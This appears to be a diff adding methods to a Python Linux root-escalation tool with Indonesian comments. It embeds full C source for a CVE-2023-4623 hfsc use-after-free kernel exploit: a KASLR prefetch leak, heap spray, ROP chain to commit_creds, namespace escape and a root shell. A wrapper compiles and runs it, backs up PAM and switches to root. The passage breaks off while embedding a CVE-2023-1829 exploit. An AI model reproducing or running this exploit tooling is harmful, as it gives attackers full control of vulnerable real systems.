@@ -120,6 +120,10 @@ _TMP_PATTERNS = [
     "/tmp/.m80_*",   # M80 CVE-2018-14634
     "/tmp/.m81_*",   # M81 CVE-2023-6246
     "/tmp/.m82_*",   # M82 CVE-2022-32250
+    "/tmp/.m83_*",   # M83 CVE-2023-4623
+    "/tmp/.m84_*",   # M84 CVE-2023-1829
+    "/tmp/.m85_*",   # M85 CVE-2023-4208
+    "/tmp/m8",       # M84 modprobe_path palsu
     "/tmp/ovlcap",    # M67 workdir exploit 3493 (dir)
     "/tmp/.dw_*.py",  # M48 DirtyWrap script
     "/tmp/.passwd_backup",  # M9 FUSE passwd backup
@@ -4308,6 +4312,12 @@ _CVE_FIX = {
     "CVE-2022-34918": {"mainline": (5, 19, 0), "stable": {}},
     # nft_object UAF (M82): fix commit 520778042ccca (5.19-rc1)
     "CVE-2022-32250": {"mainline": (5, 19, 0), "stable": {}},
+    # hfsc UAF (M83): fix 6.5.3 / stable 6.1.53, 6.4.16
+    "CVE-2023-4623": {"mainline": (6, 6, 0), "stable": {}},
+    # tcindex UAF (M84): retire tcindex, mainline 6.3
+    "CVE-2023-1829": {"mainline": (6, 3, 0), "stable": {}},
+    # cls_u32 UAF (M85): fix masuk mainline 6.5
+    "CVE-2023-4208": {"mainline": (6, 5, 0), "stable": {}},
     # --- paket Tier-2 (M74-M75): risiko crash NOL ---
     # 0492: commit 24f60085 (5.17-rc3) + stable
     "CVE-2022-0492": {"mainline": (5, 17, 0),
@@ -101481,6 +101491,10 @@ _NFT_RANGE = {
 _NFT_EXACT = {
     "CVE-2022-34918": ("5.15.0-39-generic",),
     "CVE-2022-32250": ("5.15.0-27-generic",),
+    # M84: offset dihitung dari source Ubuntu 5.15.0-25.25
+    # (README lanleft) -> HANYA build itu (anti panic).
+    "CVE-2023-1829": ("5.15.0-25-generic",
+                      "5.15.0-25.25-generic", "5.15.0-25.25"),
 }
 
 
@@ -101545,6 +101559,4386 @@ def _nft_skip(cve):
     return False, "terdampak; userns+nf_tables siap (%s)" % cve
 
 
+# --------------------------------------------------
+# PAKET sched/netlink (M83-M85): exploit Google kernelCTF
+#   (lts-6.1.36 utk M83/M85) + sumber terverifikasi (M84,
+#   source Ubuntu 5.15.0-25.25). Offset hardcoded -> gate
+#   build KETAT + verifikasi kallsyms anti-panic (bila
+#   terbaca). Jujur: build lain / header kurang -> dilewati
+#   atau compile gagal (aman, tanpa panic).
+#   M83 CVE-2023-4623 hfsc UAF; M84 CVE-2023-1829 tcindex
+#   UAF; M85 CVE-2023-4208 cls_u32 UAF (4206/4207 dikeluarkan
+#   user: stabilitas 1/10).
+# --------------------------------------------------
+
+# Build persis dengan offset hardcoded (gate _sched_skip).
+_SCHED_EXACT = {
+    "CVE-2023-4623": ("6.1.36",),
+    "CVE-2023-4208": ("6.1.36",),
+}
+
+# Syarat config kernel (dibaca dari /proc/config.gz atau
+# /boot/config-<release>; tak terbaca -> andalkan gate build).
+_SCHED_CFG = {
+    "CVE-2023-4623": ("CONFIG_NET_SCH_HFSC",),
+    "CVE-2023-4208": ("CONFIG_NET_CLS_U32", "CONFIG_NET_SCH_DRR",
+                      "CONFIG_BPF_JIT", "CONFIG_IP_NF_IPTABLES"),
+}
+
+
+def _read_kernel_config():
+    """None = tak terbaca; list baris kalau bisa dibuka."""
+    import gzip
+    for p, gz in (("/proc/config.gz", True),
+                   ("/boot/config-%s" % os.uname().release, False)):
+        try:
+            if gz:
+                with gzip.open(p, "rt") as f:
+                    return f.readlines()
+            with open(p) as f:
+                return f.readlines()
+        except (OSError, ImportError, EOFError):
+            continue
+    return None
+
+
+def _sched_cfg_ok(cve):
+    """(True, alasan) kalau config kernel memenuhi syarat CVE."""
+    opts = _SCHED_CFG.get(cve)
+    if not opts:
+        return True, "tanpa syarat config"
+    lines = _read_kernel_config()
+    if lines is None:
+        return True, ("config kernel tak terbaca - andalkan gate "
+                       "build persis")
+    bad = []
+    for o in opts:
+        got = None
+        for ln in lines:
+            if ln.startswith(o + "="):
+                got = ln.split("=", 1)[1].strip()
+                break
+            if ln.startswith("# %s is not set" % o):
+                got = "n"
+                break
+        if got in (None, "n"):
+            bad.append(o)
+    if bad:
+        return False, "config mati/tak ada: %s" % ",".join(bad)
+    return True, "config ok: %s" % ",".join(opts)
+
+
+def _sched_skip(cve):
+    """(True, alasan) kalau method net/sched (M83/M85) dilewati."""
+    st, det = userns_status()
+    if st != "ok":
+        return True, ("butuh unpriv user namespace (status: %s %s)"
+                       % (st, det))
+    if _vendor_patched(cve) is True:
+        return True, "changelog paket kernel menyebut fix %s" % cve
+    rel = os.uname().release
+    exact = _SCHED_EXACT.get(cve, ())
+    ok_rel = False
+    for e in exact:
+        # hanya "6.1.36" / "6.1.36+" (build kernelCTF); tolak
+        # flavour distro "-generic"/"-aws" (config beda ->
+        # offset beda -> panic).
+        if rel == e or rel.startswith(e + "+"):
+            ok_rel = True
+            break
+    if not ok_rel:
+        return True, "kernel %s bukan build target %s (%s)" % (
+            rel, "/".join(exact) or "?", cve)
+    ok, why = _sched_cfg_ok(cve)
+    if not ok:
+        return True, why
+    return False, "build cocok (%s); %s" % (rel, why)
+
+
+def _kallsyms_base(offsets):
+    """None = kallsyms tertutup/tak ada simbol; int = kbase
+    konsisten; 'mismatch' = beda simbol (build tak cocok ->
+    jangan jalankan, anti panic)."""
+    base = None
+    try:
+        with open("/proc/kallsyms") as f:
+            for line in f:
+                parts = line.split()
+                if len(parts) < 3:
+                    continue
+                try:
+                    addr = int(parts[0], 16)
+                except ValueError:
+                    continue
+                if not addr or parts[2] not in offsets:
+                    continue
+                b = addr - offsets[parts[2]]
+                if base is None:
+                    base = b
+                elif b != base:
+                    return "mismatch"
+    except OSError:
+        return None
+    return base
+
+
+# --- M83: CVE-2023-4623 (hfsc) sumber Google kernelCTF ---
+CVE_2023_4623_C = r'''/*
+ * M83 - CVE-2023-4623 (hfsc qdisc UAF) - Google kernelCTF
+ * Sumber: google/security-research CVE-2023-4623_lts_cos
+ *   exploit/lts-6.1.36/exploit.c (stabilitas 10/10 di lts-6.1.36).
+ * Adaptasi smoky: verifikasi kbase vs /proc/kallsyms (bila terbaca)
+ *   sebelum trigger - anti pakai alamat salah (panic); tanpa artefak
+ *   (xattr pakai O_TMPFILE); system("/bin/sh") membaca stdin =
+ *   perintah root smoky -> tulis bukti uid=0.
+ * Gate smoky: build persis 6.1.36 / 6.1.36+ (offset gadget/data
+ *   hardcoded) + userns + CONFIG_NET_SCH_HFSC + x86_64 + gcc.
+ * Prefetch gagal -> exit bersih (tanpa panic).
+ */
+
+#define _GNU_SOURCE
+#include <stdlib.h>
+#include <stdio.h>
+#include <unistd.h>
+#include <string.h>
+#include <fcntl.h>
+#include <sched.h>
+#include <errno.h>
+#include <net/if.h>
+#include <sys/socket.h>
+#include <sys/xattr.h>
+#include <sys/syscall.h>
+#include <linux/netlink.h>
+#include <linux/rtnetlink.h>
+#include <linux/pkt_cls.h>
+#include <linux/pkt_sched.h>
+#include <linux/if_arp.h>
+
+/* Prefetch kaslr leak */
+#define MIN_STEXT 0xffffffff81000000
+#define MAX_STEXT 0xffffffffbb000000
+#define BASE_INC 0x1000000
+#define SYS_GETUID 0x1a7440
+
+/* simple_xattr spray */
+#define XATTR_SPRAY 32
+#define XATTR_HEADER_SIZE 32
+#define XATTR_SLAB_LEN 1024
+#define XATTR_DATA_LEN (XATTR_SLAB_LEN/2)
+
+/* hfsc_class offsets */
+#define LEVEL_OFFSET 100
+#define CL_PARENT_OFFSET 112
+#define VT_NODE_OFFSET 192
+#define CF_NODE_OFFSET 224
+#define CL_VT_OFFSET 280
+#define CL_CVTMIN_OFFSET 312
+
+/* Data offsets */
+#define INIT_NSPROXY 0x26765c0
+#define QFQ_CHANGE_QDISC_LOC 0x295d438
+
+/* Function offsets */
+#define PREPARE_KERNEL_CRED 0x1befb0
+#define COMMIT_CREDS 0x1bed10
+#define FIND_TASK_BY_VPID 0x1b5600
+#define SWITCH_TASK_NAMESPACES 0x1bd180
+
+/* Gadget offsets */
+#define PUSH_RSI_JMP_QWORD_PTR_RSI_MINUS_0x70 0xdf26ac
+#define PUSH_RDI_POP_RBX_POP_RBP_RET_THUNK 0x09e7eb
+#define POP_RSP_POP_RBX_RET_THUNK 0x357c79
+#define POP_RDI_RET_THUNK 0x088893
+#define POP_RSI_RET_THUNK 0x0d88a3
+#define POP_RDX_RET_THUNK 0x047e72
+#define POP_RCX_RET_THUNK 0x0271ec
+#define MOV_RDI_RAX_THUNK_RCX 0x817ea9
+#define ADD_RAX_RCX_RET_THUNK 0x0d5f84
+#define PUSH_RAX_JMP_RDX_THUNK 0x94dca7
+#define POP_RSP_RET_THUNK 0x068961
+#define MOV_RAX_R14_POP_R14_RET_THUNK 0xa210ac
+#define POP_R14_RET_THUNK 0x0d88a2
+
+#define err_exit(s) do { perror(s); exit(EXIT_FAILURE); } while(0)
+
+struct tf_msg {
+    struct nlmsghdr nh;
+    struct tcmsg tm;
+#define TC_DATA_LEN 512
+    char attrbuf[TC_DATA_LEN];
+};
+
+struct if_msg {
+    struct nlmsghdr nh;
+    struct ifinfomsg ifi;
+};
+
+/* Netlink message for setting loopback up. */
+struct if_msg if_up_msg = {
+    {
+        .nlmsg_len = 32,
+        .nlmsg_type = RTM_NEWLINK,
+        .nlmsg_flags = NLM_F_REQUEST | NLM_F_ACK,
+    },
+    {
+        .ifi_family = AF_UNSPEC,
+        .ifi_type = ARPHRD_NETROM,
+        .ifi_index = 1,
+        .ifi_flags = IFF_UP,
+        .ifi_change = 1,
+    },
+
+};
+
+
+int xattr_fd;
+char rop_buf[512];
+char jop_buf[0x70];
+
+void pin_cpu (int cpu) {
+    cpu_set_t set;
+    CPU_ZERO(&set);
+    CPU_SET(cpu, &set);
+    if (sched_setaffinity(0, sizeof(set), &set))
+        err_exit("[-] sched_setaffinity");
+}
+
+/*
+ * Prefetch timing code from Daniel Gruss.
+ * https://github.com/IAIK/prefetch
+ */
+
+inline __attribute__((always_inline)) size_t rdtsc_begin () {
+  size_t a, d;
+  asm volatile (
+    "mfence\n\t"
+    "RDTSCP\n\t"
+    "mov %%rdx, %0\n\t"
+    "mov %%rax, %1\n\t"
+    "xor %%rax, %%rax\n\t"
+    "mfence\n\t"
+    : "=r" (d), "=r" (a)
+    :
+    : "%rax", "%rbx", "%rcx", "%rdx");
+  a = (d<<32) | a;
+  return a;
+}
+
+inline __attribute__((always_inline)) size_t rdtsc_end () {
+  size_t a, d;
+  asm volatile(
+    "xor %%rax, %%rax\n\t"
+    "mfence\n\t"
+    "RDTSCP\n\t"
+    "mov %%rdx, %0\n\t"
+    "mov %%rax, %1\n\t"
+    "mfence\n\t"
+    : "=r" (d), "=r" (a)
+    :
+    : "%rax", "%rbx", "%rcx", "%rdx");
+  a = (d<<32) | a;
+  return a;
+}
+
+void prefetch (void* p) {
+    asm volatile ("prefetchnta (%0)" : : "r" (p));
+    asm volatile ("prefetcht2 (%0)" : : "r" (p));
+}
+
+size_t onlyreload (void* addr) {
+    size_t time = rdtsc_begin();
+    prefetch(addr);
+    size_t delta = rdtsc_end() - time;
+    return delta;
+}
+
+/*
+ * Simple implementation of prefetch sidechannel to
+ * bypass KASLR.
+ */
+
+long kaslr_leak (int tries1, int tries2) {
+    long base = -1, addr;
+    size_t time;
+    size_t min = -1;
+
+    addr = 0xffffffff80000000;
+    for (int i = 0; i < tries1; i++) {
+        time = onlyreload(addr);
+        min = min < time ? min : time;
+    }
+
+    for (int i = 0; i < tries2; i++) {
+        for (addr = MIN_STEXT; addr <= MAX_STEXT; addr += BASE_INC) {
+            time = onlyreload(addr + SYS_GETUID);
+            if (time < min && addr < base) {
+                base = addr;
+            }
+        }
+    }
+    return base;
+}
+
+void init_rop (long *rop, long *jop, long kbase) {
+    *jop++ = kbase + POP_RSP_POP_RBX_RET_THUNK;
+    /* restore rbx */
+    *rop++ = kbase + PUSH_RDI_POP_RBX_POP_RBP_RET_THUNK;
+    *rop++ = 0;
+    /* commit_creds(prepare_kernel_cred(0)) */
+    *rop++ = kbase + POP_RDI_RET_THUNK;
+    *rop++ = 0;
+    *rop++ = kbase + PREPARE_KERNEL_CRED;
+    *rop++ = kbase + POP_RCX_RET_THUNK;
+    *rop++ = kbase + COMMIT_CREDS;
+    *rop++ = kbase + MOV_RDI_RAX_THUNK_RCX;
+    /* switch_task_namespaces(find_task_by_vpid(1, init_ns_proxy) */
+    *rop++ = kbase + POP_RDI_RET_THUNK;
+    *rop++ = 1;
+    *rop++ = kbase + FIND_TASK_BY_VPID;
+    *rop++ = kbase + POP_RSI_RET_THUNK;
+    *rop++ = kbase + INIT_NSPROXY;
+    *rop++ = kbase + POP_RCX_RET_THUNK;
+    *rop++ = kbase + SWITCH_TASK_NAMESPACES;
+    *rop++ = kbase + MOV_RDI_RAX_THUNK_RCX;
+    /* return back to the original stack */
+    *rop++ = kbase + MOV_RAX_R14_POP_R14_RET_THUNK;
+    *rop++ = 0;
+    *rop++ = kbase + POP_RDX_RET_THUNK;
+    *rop++ = kbase + POP_R14_RET_THUNK;
+    *rop++ = kbase + PUSH_RAX_JMP_RDX_THUNK;
+    *rop++ = kbase + POP_RCX_RET_THUNK;
+    *rop++ = (long)-384;
+    *rop++ = kbase + ADD_RAX_RCX_RET_THUNK;
+    *rop++ = kbase + POP_RDX_RET_THUNK;
+    *rop++ = kbase + POP_RSP_RET_THUNK;
+    *rop++ = kbase + PUSH_RAX_JMP_RDX_THUNK;
+}
+
+/* Helper functions for creating rtnetlink messages. */
+
+unsigned short add_rtattr (struct rtattr *rta, unsigned short type, unsigned short len, char *data) {
+    rta->rta_type = type;
+    rta->rta_len = RTA_LENGTH(len);
+    memcpy(RTA_DATA(rta), data, len);
+    return rta->rta_len;
+}
+
+int vuln_class_id = 0x00010001; // 1:1, classid of vulnerable RSC parent.
+int def_class_id = 0x00010002; // 1:2, classid where packets are enqueued.
+struct tf_msg newqd_msg, delc_msg, new_rsc_msg, new_fsc_msg, new_qfq_qdisc;
+
+void init_tf_msg (struct tf_msg *m) {
+    m->nh.nlmsg_flags = NLM_F_REQUEST | NLM_F_ACK;
+    m->tm.tcm_family = PF_UNSPEC;
+    m->tm.tcm_ifindex = if_nametoindex("lo");
+    m->nh.nlmsg_len = NLMSG_LENGTH(sizeof(m->tm));
+}
+
+void init_qdisc_msg (struct tf_msg *m) {
+    init_tf_msg(m);
+    m->nh.nlmsg_type = RTM_NEWQDISC;
+    m->tm.tcm_parent = -1;
+    m->tm.tcm_handle = 1 << 16;
+    m->nh.nlmsg_flags |= NLM_F_CREATE;
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_KIND, strlen("hfsc") + 1, "hfsc"));
+    struct rtattr *opts = (char *)m + NLMSG_ALIGN(m->nh.nlmsg_len);
+    short def = 2;
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_OPTIONS, 2, &def));
+}
+
+
+void init_rsc_class_msg (struct tf_msg *m) {
+    init_tf_msg(m);
+    m->nh.nlmsg_type = RTM_NEWTCLASS;
+    m->tm.tcm_parent = 1 << 16;
+    m->tm.tcm_handle = vuln_class_id;
+    m->nh.nlmsg_flags |= NLM_F_CREATE;
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_KIND, strlen("hfsc") + 1, "hfsc"));
+    struct rtattr *opts = (char *)m + NLMSG_ALIGN(m->nh.nlmsg_len);
+    opts->rta_type = TCA_OPTIONS;
+    opts->rta_len = RTA_LENGTH(0);
+    int rsc[3] = {1, 1, 1};
+    opts->rta_len += RTA_ALIGN(add_rtattr((char *)opts + opts->rta_len, TCA_HFSC_RSC, sizeof(rsc), rsc));
+    m->nh.nlmsg_len += NLMSG_ALIGN(opts->rta_len);
+}
+
+void init_fsc_class_msg (struct tf_msg *m) {
+    init_tf_msg(m);
+    m->nh.nlmsg_type = RTM_NEWTCLASS;
+    m->tm.tcm_parent = vuln_class_id;
+    m->tm.tcm_handle = def_class_id;
+    m->nh.nlmsg_flags |= NLM_F_CREATE;
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_KIND, strlen("hfsc") + 1, "hfsc"));
+    struct rtattr *opts = (char *)m + NLMSG_ALIGN(m->nh.nlmsg_len);
+    opts->rta_type = TCA_OPTIONS;
+    opts->rta_len = RTA_LENGTH(0);
+    int fsc[3] = {1, 1, 1};
+    opts->rta_len += RTA_ALIGN(add_rtattr((char *)opts + opts->rta_len, TCA_HFSC_FSC, sizeof(fsc), fsc));
+    m->nh.nlmsg_len += NLMSG_ALIGN(opts->rta_len);
+}
+
+void init_del_class_msg (struct tf_msg *m) {
+    init_tf_msg(m);
+    m->nh.nlmsg_flags = NLM_F_REQUEST | NLM_F_ACK;
+    m->nh.nlmsg_type = RTM_DELTCLASS;
+    m->tm.tcm_handle = vuln_class_id;
+}
+
+void init_qfq_qdisc_msg (struct tf_msg *m) {
+    init_tf_msg(m);
+    m->nh.nlmsg_type = RTM_NEWQDISC;
+    m->tm.tcm_parent = 0x00010002;
+    m->tm.tcm_handle = 2 << 16;
+    m->nh.nlmsg_flags |= NLM_F_CREATE;
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_KIND, strlen("qfq") + 1, "qfq"));
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_OPTIONS, sizeof(jop_buf), jop_buf));
+    m->nh.nlmsg_len += NLMSG_ALIGN(add_rtattr((char *)m + NLMSG_ALIGN(m->nh.nlmsg_len), TCA_OPTIONS, sizeof(rop_buf), rop_buf));
+}
+
+void init_nl_msgs (void) {
+    init_qdisc_msg(&newqd_msg);
+    init_del_class_msg(&delc_msg);
+    init_rsc_class_msg(&new_rsc_msg);
+    init_fsc_class_msg(&new_fsc_msg);
+}
+
+/*
+ * Send a Netlink message and check for error
+ */
+void netlink_write (int sock, struct tf_msg *m) {
+    struct {
+        struct nlmsghdr nh;
+        struct nlmsgerr ne;
+    } ack;
+    if (write(sock, m, m->nh.nlmsg_len) == -1)
+        err_exit("[-] write");
+    if (read(sock , &ack, sizeof(ack)) == -1)
+        err_exit("[-] read");
+    if (ack.ne.error) {
+        errno = -ack.ne.error;
+        perror("[-] netlink");
+    }
+}
+
+void netlink_write_noerr (int sock, struct tf_msg *m) {
+    if (write(sock, m, m->nh.nlmsg_len) == -1)
+        err_exit("[-] write");
+}
+
+/*
+ * Allocate simple_xattr objects.
+ */
+int num_xattr = 0;
+char xattr_buf[XATTR_DATA_LEN];
+void spray_simple_xattrs(int num_spray) {
+    char name[32];
+    for (int i = 0; i < num_spray; i++, num_xattr++) {
+        sprintf(name, "security.%d", num_xattr);
+        if (fsetxattr(xattr_fd, name, xattr_buf, XATTR_DATA_LEN, 0) == -1)
+            err_exit("[-] fsetxattr");
+    }
+}
+
+/*
+ * Send a message on the loopback device. Used to trigger qdisc enqueue and
+ * dequeue functions.
+ */
+void loopback_send (void) {
+    struct sockaddr iaddr = { AF_INET };
+    int inet_sock_fd = socket(PF_INET, SOCK_DGRAM, 0);
+    if (inet_sock_fd == -1)
+        err_exit("[-] inet socket");
+    if (connect(inet_sock_fd, &iaddr, sizeof(iaddr)) == -1)
+        err_exit("[-] connect");
+    if (write(inet_sock_fd, "", 1) == -1)
+        err_exit("[-] inet write");
+    close(inet_sock_fd);
+}
+
+/*
+ * Verifikasi kbase hasil leak/argv vs /proc/kallsyms bila terbaca.
+ * Kalau salah satu simbol cocok tapi slide-nya beda -> BATAL sebelum
+ * trigger (anti panic). Kallsyms tertutup -> lanjut (gate build
+ * persis 6.1.36 dari smoky yang menjamin).
+ */
+static int verify_kbase(long kb)
+{
+    FILE *f = fopen("/proc/kallsyms", "r");
+    char line[256], sym[128], type;
+    unsigned long addr, want[3];
+    const char *names[3];
+    int i, found = 0;
+    if (!f)
+        return 1;
+    want[0] = 0x1bed10UL;  names[0] = "commit_creds";
+    want[1] = 0x1befb0UL;  names[1] = "prepare_kernel_cred";
+    want[2] = 0x26765c0UL; names[2] = "init_nsproxy";
+    while (fgets(line, sizeof(line), f)) {
+        if (sscanf(line, "%lx %c %127s", &addr, &type, sym) != 3 || !addr)
+            continue;
+        for (i = 0; i < 3; i++) {
+            if (strcmp(sym, names[i]))
+                continue;
+            found++;
+            if (addr != (unsigned long)(kb + (long)want[i])) {
+                printf("[-] %s: kallsyms %lx != kbase+0x%lx - batal "
+                       "(anti panic)\n", sym, addr, want[i]);
+                fclose(f);
+                return 0;
+            }
+        }
+    }
+    fclose(f);
+    printf("[*] verify kbase vs kallsyms: %d simbol cocok/absen\n", found);
+    return 1;
+}
+
+int main (int argc, char **argv) {
+    long kernel_base;
+
+    pin_cpu(0);
+
+    /* Get kernel base from command line or prefetch side channel */
+    if (argc > 1) {
+        kernel_base = strtoul(argv[1], NULL, 16);
+        printf("[*] Using provided kernel base: %p\n", kernel_base);
+    } else {
+        printf("[*] Using prefetch to leak kernel base...\n");
+        getuid();
+        kernel_base = kaslr_leak(1000, 1000);
+        if (kernel_base == -1) {
+            printf("[*] Prefetch failed\n");
+            exit(EXIT_FAILURE);
+        }
+        printf("[*] Leaked kernel base: %p\n", kernel_base);
+    }
+
+    if (!verify_kbase(kernel_base))
+        exit(EXIT_FAILURE);
+
+    if (unshare(CLONE_NEWUSER) == -1)
+        err_exit("[-] unshare(CLONE_NEWUSER)");
+    if (unshare(CLONE_NEWNET) == -1)
+        err_exit("[-] unshare(CLONE_NEWNET)");
+
+    /* Open temporary file to use for xattr spray */
+    xattr_fd = open("/tmp/", O_TMPFILE | O_RDWR, 0664);
+    if (xattr_fd == -1)
+        err_exit("[-] open");
+
+    /* Open socket to send netlink commands to */
+    int nl_sock_fd = socket(PF_NETLINK, SOCK_RAW, NETLINK_ROUTE);
+    if (nl_sock_fd == -1)
+        err_exit("[-] nl socket");
+
+    /* Set loopback device up */
+    if_up_msg.ifi.ifi_index = if_nametoindex("lo");
+    netlink_write(nl_sock_fd, &if_up_msg);
+
+    init_nl_msgs();
+
+    /* Trigger vuln */
+    netlink_write(nl_sock_fd, &newqd_msg);
+    netlink_write(nl_sock_fd, &new_rsc_msg);
+    netlink_write(nl_sock_fd, &new_fsc_msg);
+    loopback_send();
+    delc_msg.tm.tcm_handle = def_class_id;
+    netlink_write(nl_sock_fd, &delc_msg);
+
+    printf("[*] Triggered vulnerability\n");
+
+    /* Place fake hfsc_class in xattr */
+
+    /* hfsc_class.level = 1 (must be non-zero) */
+    xattr_buf[LEVEL_OFFSET - XATTR_HEADER_SIZE] = 1;
+    /* hfsc_class.vt_node = 1 (must be odd) */
+    xattr_buf[VT_NODE_OFFSET - XATTR_HEADER_SIZE] = 1;
+    /* hfsc_class.cf_node = 1 (must be odd) */
+    xattr_buf[CF_NODE_OFFSET - XATTR_HEADER_SIZE] = 1;
+    /* hfsc_class.parent = &qfq_change_qdisc (write target)*/
+    long parent = kernel_base + QFQ_CHANGE_QDISC_LOC - CL_CVTMIN_OFFSET;
+    memcpy(xattr_buf + CL_PARENT_OFFSET - XATTR_HEADER_SIZE, &parent, 8);
+    /* hfsc_class.cl_vt = jop_gadget (write value) */
+    long cl_vt = kernel_base + PUSH_RSI_JMP_QWORD_PTR_RSI_MINUS_0x70;
+    memcpy(xattr_buf + CL_VT_OFFSET - XATTR_HEADER_SIZE, &cl_vt, 8);
+
+    printf("[*] Spraying simple_xattrs...\n");
+    /* Spray simple_xattrs */
+    delc_msg.tm.tcm_handle = vuln_class_id;
+    netlink_write(nl_sock_fd, &delc_msg);
+    spray_simple_xattrs(XATTR_SPRAY);
+
+    /* Create new default class and trigger enqueue/dequeue to overwrite
+     * qfq_change_qdisc with jop gadget */
+    new_fsc_msg.tm.tcm_parent = 1 << 16;
+    netlink_write(nl_sock_fd, &new_fsc_msg);
+
+    printf("[*] Overwriting function pointer\n");
+    loopback_send();
+
+    /* Prepare ROP chain at an offset of 4 bytes. With the 4-byte rtattr 
+    header it will be at an 8-byte offset from rsi, allowing it to be reached 
+    with `push rsi ; pop rsp ; pop rbx` for the stack pivot */
+    init_rop(rop_buf + 4, jop_buf, kernel_base);
+
+    /* Create QFQ qdisc */
+    init_qfq_qdisc_msg(&new_qfq_qdisc);
+    netlink_write_noerr(nl_sock_fd, &new_qfq_qdisc);
+
+    /* Call overwritten function pointer */
+    printf("[*] Triggering ROP chain\n");
+    netlink_write_noerr(nl_sock_fd, &new_qfq_qdisc);
+
+    if (getuid()) {
+        printf("[-] Privesc failed\n");
+        exit(EXIT_FAILURE);
+    }
+
+    printf("[+] Returned from ROP\n");
+
+    int mntns_fd = open("/proc/1/ns/mnt", O_RDONLY);
+    if (mntns_fd == -1)
+        perror("[-] open(/proc/1/ns/mnt)");
+
+    int netns_fd = open("/proc/1/ns/net", O_RDONLY);
+    if (netns_fd == -1)
+        perror("[-] open(/proc/1/ns/net)");
+
+    int pidns_fd = open("/proc/1/ns/pid", O_RDONLY);
+    if (pidns_fd == -1)
+        perror("[-] open(/proc/1/ns/pid)");
+
+    if (setns(mntns_fd, CLONE_NEWNS) == -1)
+        perror("[-] setns mnt");
+    if (setns(netns_fd, CLONE_NEWNET) == -1)
+        perror("[-] setns net");
+    if (setns(pidns_fd, CLONE_NEWPID) == -1)
+        perror("[-] setns pid");
+
+    printf("[*] Launching shell\n");
+    system("/bin/sh");
+}
+'''
+
+
+def try_cve_2023_4623():
+    log("\n[=== METHOD 83: CVE-2023-4623 (hfsc qdisc UAF) ===]\n")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M83"):
+        return False
+    skip, why = _sched_skip("CVE-2023-4623")
+    if skip:
+        log("[-] CVE-2023-4623 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-4623): %s" % why)
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    _oldexp_backup_pam("m83")
+    args = []
+    kb = _kallsyms_base({"commit_creds": 0x1bed10,
+                         "prepare_kernel_cred": 0x1befb0,
+                         "init_nsproxy": 0x26765c0})
+    if kb == "mismatch":
+        log("[-] offset build target tak cocok dgn kallsyms - "
+            "dilewati (anti panic)")
+        return False
+    if kb:
+        log("[*] kbase dari kallsyms: 0x%x (lewati prefetch)" % kb)
+        args = ["%x" % kb]
+    ok, out = _oldexp_run("m83", CVE_2023_4623_C,
+                          ["-static", "-w", "-O2",
+                           "-Wno-incompatible-pointer-types",
+                           "-Wno-format"],
+                          args=args, timeout=180)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m83")
+    if good:
+        log("[+++] CVE-2023-4623 sukses - bukti uid=0(root) di "
+            "/tmp/.m83_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-4623 gagal (bukan build 6.1.36 / prefetch "
+        "gagal / exploit tak cocok)")
+    return False
+
+
+# --- M84: CVE-2023-1829 (tcindex) sumber lanleft ------------
+CVE_2023_1829_SRCS = ['src/cls.c', 'src/keyring.c', 'src/local_netlink.c', 'src/log.c', 'src/main.c', 'src/modprobe_path.c', 'src/rtnetlink.c', 'src/setup.c', 'src/uring.c']
+CVE_2023_1829_FILES = {
+    'inc/cls.h': r'''#ifndef _CLASSIFIERS_H_
+#define _CLASSIFIERS_H_
+
+#include <stdint.h>
+ 
+#define TRIG_HOST "127.0.0.1" // 107.16.25.12 10.2.0.4 101.15.2.12 127.0.0.1
+#define TRIG_PORT 9999
+#define PORT_SERVER 9999
+#define ADDR_SERVER 0x6b10190c // 0x0a020004 0x6b10190c
+#define ADDR_GW 0x6b1019ff
+
+#define ACT_INIT_SIZE NLA_ALIGN(sizeof(struct tc_connmark)+sizeof(struct nlattr)*2)
+#define ACT_OPS_SIZE NLA_ALIGN(ACT_INIT_SIZE+sizeof(struct nlattr)*2 + NLA_ALIGN(9))
+#define ACT_SIZE NLA_ALIGN(ACT_OPS_SIZE+sizeof(struct nlattr))
+#define EXTS_SIZE NLA_ALIGN(ACT_SIZE+sizeof(struct nlattr)+sizeof(struct nlattr)*4+4*4)
+#define CLS_SIZE NLA_ALIGN(sizeof(struct nlmsghdr)+sizeof(struct tcmsg) + sizeof(struct nlattr) + 8 + sizeof(struct nlattr) + 4 + EXTS_SIZE + 256)
+
+
+#define LINKDATA_SIZE NLA_ALIGN(sizeof(struct nlattr)*3 + 4*3)
+#define LINKINFO_SIZE NLA_ALIGN(sizeof(struct nlattr) + 8)
+#define LINK_SIZE NLA_ALIGN(sizeof(struct nlmsghdr) + sizeof(struct ifinfomsg)+ LINKINFO_SIZE + sizeof(struct nlattr) + 12 + 256)
+
+#define BUF_SIZE 8192
+
+#define DSMARK_SIZE (NLA_ALIGN(sizeof(uint16_t) + sizeof(struct nlattr))*2 + sizeof(struct nlattr))
+#define QDISC_SIZE NLA_ALIGN(sizeof(struct nlmsghdr) + sizeof(struct tcmsg) + sizeof(struct nlattr) + NLA_ALIGN(10) + sizeof(struct nlattr) + 4 + DSMARK_SIZE + 256)
+
+#define ADDR_SIZE NLA_ALIGN(sizeof(struct nlmsghdr) + sizeof(struct ifaddrmsg) + sizeof(struct nlattr)*2 + 4*2 + 256)
+
+
